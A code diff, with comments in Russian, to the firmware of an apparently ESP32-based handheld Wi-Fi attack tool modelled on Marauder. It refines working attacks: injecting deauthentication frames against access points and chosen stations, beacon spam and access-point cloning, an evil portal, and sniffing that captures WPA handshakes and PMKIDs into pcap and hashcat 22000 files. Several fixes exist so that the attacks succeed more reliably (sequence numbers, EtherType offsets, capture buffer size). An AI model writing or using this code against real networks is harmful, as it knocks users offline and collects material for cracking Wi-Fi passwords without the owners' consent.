@@ -39,6 +39,8 @@ static void wfInit() {
 // Единая точка скана: заполняет s_aps, закрывает async-скан. Возвращает число AP.
 static int wfScanList(bool hidden) {
   WiFi.scanDelete();
+  // Сигнатура core 2.0.17 (WiFiScan.h:34): (async, show_hidden, passive,
+  // max_ms_per_chan, channel, ssid, bssid). 300 мс/канал.
   int n = WiFi.scanNetworks(false, hidden, false, 300); // sync, 300ms/chan
   s_apN = n < 0 ? 0 : (n > WF_AP_MAX ? WF_AP_MAX : n);
   for (int i = 0; i < s_apN; i++) {
@@ -76,25 +78,28 @@ static void wfEndBusy()   { wfBusy = false; }
 // Вход: title, hint. Выход: -1 = выход (long, или клик при clickExit),
 // иначе индекс выбранного AP (клик).
 static int wfApListUi(const char* title, const char* hint, bool clickExit) {
-  int n = s_apN, sel = 0;
+  int n = s_apN, sel = 0, drawn = -1;
   for (;;) {
-    gfxHeader(title);
-    if (n == 0) gfxNote("no nets (scan fail?)");
-    int first = 0;
-    if (n > 5) {
-      first = sel - 2;
-      if (first < 0) first = 0;
-      if (first > n - 5) first = n - 5;
+    if (drawn != sel) {          // fillScreen только при СМЕНЕ экрана/выбора
+      gfxHeader(title);
+      if (n == 0) gfxNote("no nets (scan fail?)");
+      int first = 0;
+      if (n > 5) {
+        first = sel - 2;
+        if (first < 0) first = 0;
+        if (first > n - 5) first = n - 5;
+      }
+      for (int i = first; i < first + 5 && i < n; i++) {
+        tft.setTextFont(1);
+        tft.setTextColor(i == sel ? TFT_YELLOW : TFT_WHITE);
+        tft.setCursor(0, gfxY);
+        tft.printf("%c%-15s c%02d %4d", i == sel ? '>' : ' ', s_aps[i].ssid,
+                   s_aps[i].ch, s_aps[i].rssi);
+        gfxY += 10;
+      }
+      gfxNote(hint);
+      drawn = sel;
     }
-    for (int i = first; i < first + 5 && i < n; i++) {
-      tft.setTextFont(1);
-      tft.setTextColor(i == sel ? TFT_YELLOW : TFT_WHITE);
-      tft.setCursor(0, gfxY);
-      tft.printf("%c%-15s c%02d %4d", i == sel ? '>' : ' ', s_aps[i].ssid,
-                 s_aps[i].ch, s_aps[i].rssi);
-      gfxY += 10;
-    }
-    gfxNote(hint);
     int d = enc.ticks();
     int ev = enc.poll();
     if (n > 0 && d) sel = ((sel + d) % n + n) % n;
@@ -115,11 +120,33 @@ static void wfScanView() {
 
 // ---------- 2/3. Deauth: ротор по AP и цель по выбору ----------
 static uint8_t s_deauthFrame[26];
+// Sequence counter всех инъекций: во фреймах с нулевым seq станции могут
+// отбрасывать дубликаты (802.11 replay check по seq+frag на TID). Marauder
+// использует статичный 0xF0FF — здесь честный ротатор.
+static uint16_t s_seq = 0;
+static int8_t s_seqMode = -1; // -1 = не калиброван, 0 = en_sys_seq false, 1 = true
+static bool injectFrame(uint8_t* f, int len) {
+  uint16_t s = s_seq++;
+  // Seq Control (octets 22-23, LE): 4 бита frag, 12 бит seq
+  f[22] = (uint8_t)((s & 0x0F) << 4);
+  f[23] = (uint8_t)(s >> 4);
+  // ESP-IDF: после setup драйвера en_sys_seq=false может возвращать
+  // ESP_ERR_WIFI_ARG; Marauder работает с false на WIFI_IF_AP. Калибровка
+  // на первом кадре: пробуем false, при отказе true, режим запоминаем.
+  for (int t = 0; t < 2; t++) {
+    bool mode = (s_seqMode < 0) ? (bool)t : (bool)s_seqMode;
+    if (esp_wifi_80211_tx(WIFI_IF_AP, f, len, mode) == ESP_OK) {
+      if (s_seqMode < 0) { s_seqMode = t; logf("[inj] en_sys_seq=%d", t); }
+      return true;
+    }
+  }
+  return false;
+}
 // dst = nullptr → broadcast (всех клиентов AP), иначе targeted по станции.
 static void buildDeauthTo(const uint8_t* bssid, const uint8_t* dst) {
   memset(s_deauthFrame, 0, sizeof s_deauthFrame);
   s_deauthFrame[0] = 0xC0; s_deauthFrame[1] = 0x00;         // Deauth, rev 0
-  s_deauthFrame[2] = 0x2C; s_deauthFrame[3] = 0x00;         // duration
+  s_deauthFrame[2] = 0x3A; s_deauthFrame[3] = 0x01;         // duration (как Marauder)
   if (dst) memcpy(s_deauthFrame + 4, dst, 6);                // addr1 = станция
   else     memset(s_deauthFrame + 4, 0xFF, 6);               // addr1 broadcast
   memcpy(s_deauthFrame + 10, bssid, 6);                      // addr2 = source AP
@@ -130,10 +157,16 @@ static void buildDeauth(const uint8_t* bssid) { buildDeauthTo(bssid, nullptr); }
 
 // Инъекция идёт с WIFI_IF_AP; канал инжекции = канал AP: старт AP на канале
 // цели (ap_config.ap.channel — единственный применяемый путь в чистом AP).
+static int s_apChCur = -1;
+static void wfApOff() { WiFi.softAPdisconnect(true); s_apChCur = -1; }
 static void wfApOnCh(int ch) {
-  WiFi.softAPdisconnect(true);
+  // Перезапуск AP = ~80 мс. При роторе по AP одной волны часто канал тот же —
+  // кэш исключает лишние перезапуски (деаут-спам/beacon-list ускоряются).
+  if (ch == s_apChCur) return;
+  wfApOff();
   WiFi.softAP("ONI-mgmt", nullptr, ch, 0, 10);
   delay(80);
+  s_apChCur = ch;
 }
 // Строка статуса поверх графической области (y=64, font1)
 static void wfSpamPrintf(const char* fmt, ...) {
@@ -157,14 +190,13 @@ static void wfDeauthSpam() {
     wfApOnCh(a.ch);
     buildDeauth(a.bssid);
     for (int k = 0; k < 16 && wfBusy && !wfStopRequested(); k++) {
-      esp_wifi_80211_tx(WIFI_IF_AP, s_deauthFrame, 26, false);
-      sent++;
+      if (injectFrame(s_deauthFrame, 26)) sent++;
       delay(2);
     }
     wfSpamPrintf("AP %d/%d c%02d sent=%ld", i % n + 1, n, a.ch, sent);
     i++;
   }
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   logf("[deauth] rot stopped sent=%ld", sent);
 }
@@ -185,13 +217,12 @@ static void wfDeauthTarget() {
   long sent = 0;
   while (wfBusy && !wfStopRequested()) {
     for (int k = 0; k < 32; k++) {
-      esp_wifi_80211_tx(WIFI_IF_AP, s_deauthFrame, 26, false);
-      sent++;
+      if (injectFrame(s_deauthFrame, 26)) sent++;
       delay(2);
     }
     wfSpamPrintf("sent=%ld ch%d", sent, a.ch);
   }
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   logf("[deauth] target '%s' stopped sent=%ld", a.ssid, sent);
 }
@@ -266,7 +297,7 @@ static void wfEvilPortal() {
   delete s_web;
   s_web = nullptr;
   s_dns.stop();
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   gfxNote("STOP: portal off");
 }
@@ -275,7 +306,11 @@ static void wfEvilPortal() {
 // Очередь promisc-кадров (общая: EAPOL-сниффер и PMKID)
 #define HS_MAX_FILES 8
 #define HS_Q_LEN 32
-struct HsPkt { uint16_t len; uint32_t ms; uint8_t bssid[6]; uint8_t data[128]; };
+// data[160]: EAPOL M1 с PMKID на QoS-кадре = 24+2(QoS)+8(LLC)+4(ethertype)
+// + EAPOL(~90) + FCS ≈ 130+ байт; PMKID-элемент — в ХВОСТЕ. Буфер 128 обрезал
+// хвост → PMKID не находился, а pcap-записи были усечены (handshake не собирался).
+#define HS_MAXLEN 160
+struct HsPkt { uint16_t len; uint32_t ms; uint8_t bssid[6]; uint8_t data[HS_MAXLEN]; };
 static volatile HsPkt s_hsQ[HS_Q_LEN];
 static volatile uint8_t s_hsW = 0, s_hsR = 0;
 static uint8_t s_hsBssid[HS_MAX_FILES][6];
@@ -290,8 +325,11 @@ static void hsWritePcapHeader(File& f) {
 static void hsWritePcapRec(File& f, uint32_t ms, const uint8_t* d, uint16_t n) {
   uint8_t rh[16];
   uint32_t sec = ms / 1000, usec = (ms % 1000) * 1000;
+  // caplen/orig_len — uint32: memcpy 4 байт из uint16_t читал 2 байта стека
+  // за переменной → мусор в старших байтах длины → битый pcap.
+  uint32_t n32 = n;
   memcpy(rh, &sec, 4); memcpy(rh + 4, &usec, 4);
-  memcpy(rh + 8, &n, 4); memcpy(rh + 12, &n, 4);
+  memcpy(rh + 8, &n32, 4); memcpy(rh + 12, &n32, 4);
   f.write(rh, 16);
   f.write(d, n);
 }
@@ -337,7 +375,7 @@ static void IRAM_ATTR snifRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   s_snW = w;
 }
 
-// Общая рамка сниффера: включение/хоп ch1-11/разбор очереди/стоп.
+// Общая рамка сниффера: включение/хоп ch1-13/разбор очереди/стоп.
 // onPkt: разбор пакета (NULL = только счётчик). hopMs: смена канала.
 static void snifRun(const char* title, uint32_t hopMs,
                     void (*onPkt)(const SnifPkt&), const char* sdPath) {
@@ -349,19 +387,19 @@ static void snifRun(const char* title, uint32_t hopMs,
     if (!rf) { sdEndWork(); gfxNote("open FAIL"); return; }
     if (rf.size() == 0) hsWritePcapHeader(rf);
   }
-  gfxNote("hop ch1-11 key=stop");
+  gfxNote("hop ch1-13 key=stop");
   s_snW = s_snR = 0; s_snPkts = 0;
   memset((void*)s_snChUtil, 0, sizeof s_snChUtil);
   esp_wifi_set_promiscuous_rx_cb(snifRxCb);
   esp_wifi_set_promiscuous(true);
   wfBeginBusy();
   uint8_t ch = 1;
-  uint32_t chAt = 0, rateAt = 0;
+  uint32_t chAt = 0, rateAt = 0, flushAt = 0;
   uint32_t ratePkts = 0;
   while (wfBusy && !wfStopRequested()) {
     if (millis() - chAt >= hopMs) {
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 11 + 1;
+      ch = ch % 13 + 1;
       chAt = millis();
     }
     while (s_snR != s_snW) {
@@ -371,7 +409,10 @@ static void snifRun(const char* title, uint32_t hopMs,
       if (onPkt) onPkt(pk);
       if (rf) { hsWritePcapRec(rf, pk.ms, pk.data, pk.len); }
     }
-    if (rf) rf.flush();
+    // flush по таймеру: SD-синхронизация на каждой итерации (delay(2) =>
+    // ~500 Гц) съедала пропускную способность и роняла очередь (dropped
+    // кадры в промискуитете). 250 мс = теряем <=250 мс буфера при сбросе.
+    if (rf && millis() - flushAt >= 250) { rf.flush(); flushAt = millis(); }
     if (millis() - rateAt >= 1000) {
       ratePkts = s_snPkts - ratePkts;
       rateAt = millis();
@@ -387,9 +428,11 @@ static void snifRun(const char* title, uint32_t hopMs,
 
 // Разборчики (пишут строки в строку статуса; экран 80x160 = 12 строк font1)
 static void probeCb(const SnifPkt& pk) {
-  // Probe Request: [24..]=tagged params, tag 0 (SSID)
-  if (pk.len < 27) return;
-  for (int i = 24; i + 2 <= pk.len;) {
+  // Probe Request: 24 B заголовок + 12 B fixed (timestamp/interval/cap) =>
+  // tagged parameters с 36. Парсинг с 24 читал timestamp как теги (рандомный
+  // скачок) -> имена ловились только случайно.
+  if (pk.len < 38) return;
+  for (int i = 36; i + 2 <= pk.len;) {
     uint8_t tid = pk.data[i], tlen = pk.data[i + 1];
     if (tid == 0 && tlen > 0 && i + 2 + tlen <= pk.len) {
       char ssid[34]; int n = tlen > 32 ? 32 : tlen;
@@ -423,7 +466,7 @@ static void wfRawCapture() {
 // Channel Analyzer: счётчики по каналам за 10 с, гистограмма 13 каналов.
 static void wfChanAnalyzer() {
   gfxHeader("CHAN ANALYZER");
-  gfxNote("10s count ch1-11 key=stop");
+  gfxNote("10s count ch1-13 key=stop");
   snifMask(0);
   s_snW = s_snR = 0; s_snPkts = 0;
   memset((void*)s_snChUtil, 0, sizeof s_snChUtil);
@@ -435,7 +478,7 @@ static void wfChanAnalyzer() {
   while (wfBusy && !wfStopRequested() && millis() - t0 < 10000) {
     if (millis() - chAt >= 700) {
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 11 + 1;
+      ch = ch % 13 + 1;
       chAt = millis();
     }
     while (s_snR != s_snW) { s_snR = (s_snR + 1) % SNIF_Q_LEN; } // только счётчики
@@ -445,12 +488,12 @@ static void wfChanAnalyzer() {
   esp_wifi_set_promiscuous(false);
   wfEndBusy();
   uint16_t mx = 1;
-  for (int i = 0; i < 11; i++) if (s_snChUtil[i] > mx) mx = s_snChUtil[i];
-  // 11 каналов в 2 колонки по 6 строк (шаг 8 px от y=16 до 64 — полоса
+  for (int i = 0; i < 13; i++) if (s_snChUtil[i] > mx) mx = s_snChUtil[i];
+  // 13 каналов в 2 колонки по 7 строк (шаг 8 px от y=16 до 72 — полоса
   // статуса не затирается). Бар = 6 символов, масштаб от максимума.
   tft.setTextFont(1);
-  for (int i = 0; i < 11; i++) {
-    int col = i / 6, row = i % 6;
+  for (int i = 0; i < 13; i++) {
+    int col = i / 7, row = i % 7;
     int w = (int)((uint32_t)s_snChUtil[i] * 6 / mx);
     int x = col * 80;
     int y = 16 + row * 8;
@@ -462,7 +505,7 @@ static void wfChanAnalyzer() {
     for (int k = 0; k < w; k++) tft.print('#');
   }
   logf("[chanutil] %u", s_snPkts);
-  for (int i = 0; i < 11; i++) logf("  ch%-2d %u", i + 1, s_snChUtil[i]);
+  for (int i = 0; i < 13; i++) logf("  ch%-2d %u", i + 1, s_snChUtil[i]);
 }
 
 // ---------- 6b. Сбор станций (для targeted deauth) ----------
@@ -492,25 +535,28 @@ static void IRAM_ATTR staRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
 
 // Список станций: UI по образцу wfApListUi. Возвращает индекс или -1.
 static int wfStaListUi(const char* title, const char* hint, bool clickExit) {
-  int sel = 0;
+  int sel = 0, drawn = -1;
   for (;;) {
-    gfxHeader(title);
-    if (s_staN == 0) gfxNote("no stations");
-    int first = 0;
-    if (s_staN > 5) {
-      first = sel - 2;
-      if (first < 0) first = 0;
-      if (first > s_staN - 5) first = s_staN - 5;
+    if (drawn != sel) {           // fillScreen только при смене выбора
+      gfxHeader(title);
+      if (s_staN == 0) gfxNote("no stations");
+      int first = 0;
+      if (s_staN > 5) {
+        first = sel - 2;
+        if (first < 0) first = 0;
+        if (first > s_staN - 5) first = s_staN - 5;
+      }
+      for (int i = first; i < first + 5 && i < s_staN; i++) {
+        tft.setTextFont(1);
+        tft.setTextColor(i == sel ? TFT_YELLOW : TFT_WHITE);
+        tft.setCursor(0, gfxY);
+        tft.printf("%c%02X:%02X:%02X %4d", i == sel ? '>' : ' ',
+                   s_stas[i].mac[0], s_stas[i].mac[1], s_stas[i].mac[2], s_stas[i].rssi);
+        gfxY += 10;
+      }
+      gfxNote(hint);
+      drawn = sel;
     }
-    for (int i = first; i < first + 5 && i < s_staN; i++) {
-      tft.setTextFont(1);
-      tft.setTextColor(i == sel ? TFT_YELLOW : TFT_WHITE);
-      tft.setCursor(0, gfxY);
-      tft.printf("%c%02X:%02X:%02X %4d", i == sel ? '>' : ' ',
-                 s_stas[i].mac[0], s_stas[i].mac[1], s_stas[i].mac[2], s_stas[i].rssi);
-      gfxY += 10;
-    }
-    gfxNote(hint);
     int d = enc.ticks();
     int ev = enc.poll();
     if (s_staN > 0 && d) sel = ((sel + d) % s_staN + s_staN) % s_staN;
@@ -562,13 +608,12 @@ static void wfDeauthTargetSta() {
   long sent = 0;
   while (wfBusy && !wfStopRequested()) {
     for (int k = 0; k < 32; k++) {
-      esp_wifi_80211_tx(WIFI_IF_AP, s_deauthFrame, 26, false);
-      sent++;
+      if (injectFrame(s_deauthFrame, 26)) sent++;
       delay(2);
     }
     wfSpamPrintf("sent=%ld", sent);
   }
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   logf("[deauth-sta] ap='%s' sent=%ld", a.ssid, sent);
 }
@@ -579,8 +624,9 @@ static void wfDeauthTargetSta() {
 // фиксированным смещением) → устойчиво к QoS/заголовкам. Строка 22000:
 // SSID*:<BSSID>:<STA>:<PMKID> (hex uppercase). STA = addr1 msg1: PMKID
 // привязан к паре (AP,STA) — подстановка чужого MAC ломает хеш.
-static int s_pmkDups = 0;
-static uint8_t s_pmkSeen[8][6];
+#define PMK_MAX 8
+static uint8_t s_pmkSeen[PMK_MAX][12]; // пара (BSSID,STA): PMKID привязан к паре
+static int s_pmkN = 0;
 
 static void IRAM_ATTR pmkidRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   if (type != WIFI_PKT_DATA) return;
@@ -591,19 +637,19 @@ static void IRAM_ATTR pmkidRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   uint8_t fc = f[0];
   int hlen = ((fc & 0x80) ? 26 : 24);          // +QoS
   if (len < hlen + 14 + 4) return;
-  if (!(f[hlen + 12] == 0x88 && f[hlen + 13] == 0x8E)) return;  // ethertype EAPOL
+  if (!(f[hlen + 6] == 0x88 && f[hlen + 7] == 0x8E)) return; // EtherType на hlen+6
   // паттерн vendor-элемента PMKID в хвосте кадра
   int found = -1;
-  for (int i = hlen + 14; i + 6 <= len; i++)
+  for (int i = hlen + 12; i + 6 <= len; i++)
     if (f[i] == 0xDD && f[i + 1] == 0x14 && f[i + 2] == 0x00 &&
         f[i + 3] == 0x0F && f[i + 4] == 0xAC && f[i + 5] == 0x04) { found = i; break; }
   if (found < 0) return;
   if (len < found + 6 + 16) return;
   uint8_t w = (s_hsW + 1) % HS_Q_LEN;
   if (w == s_hsR) return;
-  uint16_t n = len > 128 ? 128 : len;
+  uint16_t n = len > HS_MAXLEN ? HS_MAXLEN : len;
   memcpy((void*)s_hsQ[s_hsW].data, f, n);
-  memcpy((void*)s_hsQ[s_hsW].bssid, f + 10, 6); // addr2 = AP
+  memcpy((void*)s_hsQ[s_hsW].bssid, f + 10, 6); // addr2 = AP (FromDS: M1)
   s_hsQ[s_hsW].len = n;
   s_hsQ[s_hsW].ms = millis();
   s_hsW = w;
@@ -632,8 +678,8 @@ static void wfPmkidSniff() {
   File f = SD.open("/handshakes/pmkid.22000", FILE_APPEND);
   if (!f) { sdEndWork(); gfxNote("open FAIL"); return; }
   gfxRow(cached > 0, "nets cached=%d", cached);
-  gfxNote("promisc ch1-11 key=stop");
-  s_hsW = s_hsR = 0; s_pmkDups = 0; s_hsCount = 0;
+  gfxNote("promisc ch1-13 key=stop");
+  s_hsW = s_hsR = 0; s_pmkN = 0;
   memset(s_pmkSeen, 0, sizeof s_pmkSeen);
   esp_wifi_set_promiscuous_rx_cb(pmkidRxCb);
   esp_wifi_set_promiscuous(true);
@@ -644,7 +690,7 @@ static void wfPmkidSniff() {
   while (wfBusy && !wfStopRequested()) {
     if (millis() - chAt >= 300) {
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 11 + 1;
+      ch = ch % 13 + 1;
       chAt = millis();
     }
     while (s_hsR != s_hsW) {
@@ -661,14 +707,16 @@ static void wfPmkidSniff() {
       const uint8_t* sta   = pk.data + 4;   // addr1 = станция (SPA)
       static const uint8_t bcast[6] = { 0xFF,0xFF,0xFF,0xFF,0xFF,0xFF };
       if (memcmp(sta, bcast, 6) == 0) { total++; continue; }
-      // дедуп по паре (AP,STA): PMKID на пару один
+      // дедуп по паре (AP,STA): PMKID привязан к паре, у каждой станции свой
       bool dup = false;
-      for (int i = 0; i < s_hsCount; i++)
-        if (memcmp(s_pmkSeen[i], bssid, 6) == 0) { dup = true; break; }
-      if (dup) { s_pmkDups++; total++; continue; }
-      if (s_hsCount >= 8) { total++; continue; }
-      memcpy(s_pmkSeen[s_hsCount], bssid, 6);
-      s_hsCount++;
+      for (int i = 0; i < s_pmkN; i++)
+        if (memcmp(s_pmkSeen[i], bssid, 6) == 0 &&
+            memcmp(s_pmkSeen[i] + 6, sta, 6) == 0) { dup = true; break; }
+      if (dup) { total++; continue; }
+      if (s_pmkN >= PMK_MAX) { total++; continue; }
+      memcpy(s_pmkSeen[s_pmkN], bssid, 6);
+      memcpy(s_pmkSeen[s_pmkN] + 6, sta, 6);
+      s_pmkN++;
       char ssid[64]; strcpy(ssid, "?");
       for (int a = 0; a < s_apN; a++)
         if (memcmp(s_aps[a].bssid, bssid, 6) == 0) { strcpy(ssid, s_aps[a].ssid); break; }
@@ -694,7 +742,7 @@ static void wfPmkidSniff() {
   }
   esp_wifi_set_promiscuous(false);
   f.close();
-  s_hsCount = 0; s_hsW = s_hsR = 0;
+  s_pmkN = 0; s_hsW = s_hsR = 0;
   sdEndWork();
   wfEndBusy();
   gfxNote("STOP: /handshakes/pmkid.22000");
@@ -717,6 +765,11 @@ static void buildBeacon(const char* ssid, const uint8_t* bssid, bool wpa) {
   memset(s_beacon + 4, 0xFF, 6);                        // addr1 broadcast
   memcpy(s_beacon + 10, bssid, 6);                      // addr2 src = BSSID
   memcpy(s_beacon + 16, bssid, 6);                      // addr3 = BSSID
+  // Timestamp (octets 24-31, LE): микросекунды TSF. Нулевой timestamp во
+  // всех beacon — станции считают станцию нерабочей и не отображают её.
+  uint32_t us = micros();
+  memcpy(s_beacon + 24, &us, 4);                        // младшие 32 бита
+  s_beacon[28] = (uint8_t)(millis() / 1000);            // старшие — грубо, моно
   s_beacon[32] = 0x64; s_beacon[33] = 0x00;             // interval 100 TU
   s_beacon[34] = 0x11; s_beacon[35] = 0x04;             // caps: ESS+short slot+RSN
   int i = 36;
@@ -764,21 +817,20 @@ static void beaconSpamCore(int mode) { // 0 = случайные SSID, 1 = кл�
       memcpy(bssid, a.bssid, 6);
     } else {
       ssid = SPAM_SSIDS[i % sn];
-      ch = i % 11 + 1;
+      ch = i % 13 + 1;
       for (int k = 0; k < 6; k++) bssid[k] = (uint8_t)((i * 53 + k * 197 + 13) & 0xFE);
       bssid[0] |= 0x02; // locally administered, unicast
     }
     wfApOnCh(ch);
     buildBeacon(ssid, bssid, true);
     for (int k = 0; k < 8 && wfBusy && !wfStopRequested(); k++) {
-      esp_wifi_80211_tx(WIFI_IF_AP, s_beacon, s_beaconLen, false);
-      sent++;
+      if (injectFrame(s_beacon, s_beaconLen)) sent++;
       delay(2);
     }
     wfSpamPrintf("#%d '%.10s' c%d s=%ld", i, ssid, ch, sent);
     i++;
   }
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   logf("[beacon] mode=%d sent=%ld", mode, sent);
 }
@@ -802,13 +854,12 @@ static void wfApClone() {
   long sent = 0;
   while (wfBusy && !wfStopRequested()) {
     for (int k = 0; k < 16 && wfBusy && !wfStopRequested(); k++) {
-      esp_wifi_80211_tx(WIFI_IF_AP, s_beacon, s_beaconLen, false);
-      sent++;
+      if (injectFrame(s_beacon, s_beaconLen)) sent++;
       delay(2);
     }
     wfSpamPrintf("clone sent=%ld", sent);
   }
-  WiFi.softAPdisconnect(true);
+  wfApOff();
   wfEndBusy();
   logf("[clone] '%s' sent=%ld", a.ssid, sent);
 }
@@ -825,13 +876,17 @@ static void IRAM_ATTR hsRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   uint8_t fc = f[0];
   bool isData = (fc & 0x0C) == 0x08;
   if (!isData) return;
-  const uint8_t* bssid = f + 10; // addr3
+  const uint8_t* bssid = f + 16; // addr3 = BSSID при ToDS и FromDS. addr2 (f+10)
+                                 // на ToDS (M2/M4 от станции) = MAC станции:
+                                 // на нём handshake резался на два файла.
   int hlen = ((fc & 0x80) ? 26 : 24); // +QoS
   if (len < hlen + 14 + 4) return;
-  if (f[hlen + 12] == 0x88 && f[hlen + 13] == 0x8E) { // ethertype EAPOL
+  // EtherType по RFC1042: LLC(AA AA 03)+SNAP OUI(00 00 00) = 8 байт от начала
+  // payload, EtherType на hlen+6 (24+6=30 — совпадает с Marauder payload[30]).
+  if (f[hlen + 6] == 0x88 && f[hlen + 7] == 0x8E) { // ethertype EAPOL
     uint8_t w = (s_hsW + 1) % HS_Q_LEN;
     if (w != s_hsR) {
-      uint16_t n = len > 128 ? 128 : len;
+      uint16_t n = len > HS_MAXLEN ? HS_MAXLEN : len;
       memcpy((void*)s_hsQ[s_hsW].data, f, n);
       memcpy((void*)s_hsQ[s_hsW].bssid, bssid, 6);
       s_hsQ[s_hsW].len = n;
@@ -870,7 +925,7 @@ static void wfHandshakeSniff() {
   int cached = wfScanList(true);
   if (!sdBeginWork()) { gfxNote("SD mount FAIL"); return; }
   gfxRow(cached > 0, "nets cached=%d", cached);
-  gfxNote("promisc ch1-11 key=stop");
+  gfxNote("promisc ch1-13 key=stop");
   esp_wifi_set_promiscuous_rx_cb(hsRxCb);
   esp_wifi_set_promiscuous(true);
   wfBeginBusy();
@@ -880,7 +935,7 @@ static void wfHandshakeSniff() {
   while (wfBusy && !wfStopRequested()) {
     if (millis() - chAt >= 300) {
       esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-      ch = ch % 11 + 1;
+      ch = ch % 13 + 1;
       chAt = millis();
     }
     while (s_hsR != s_hsW) {
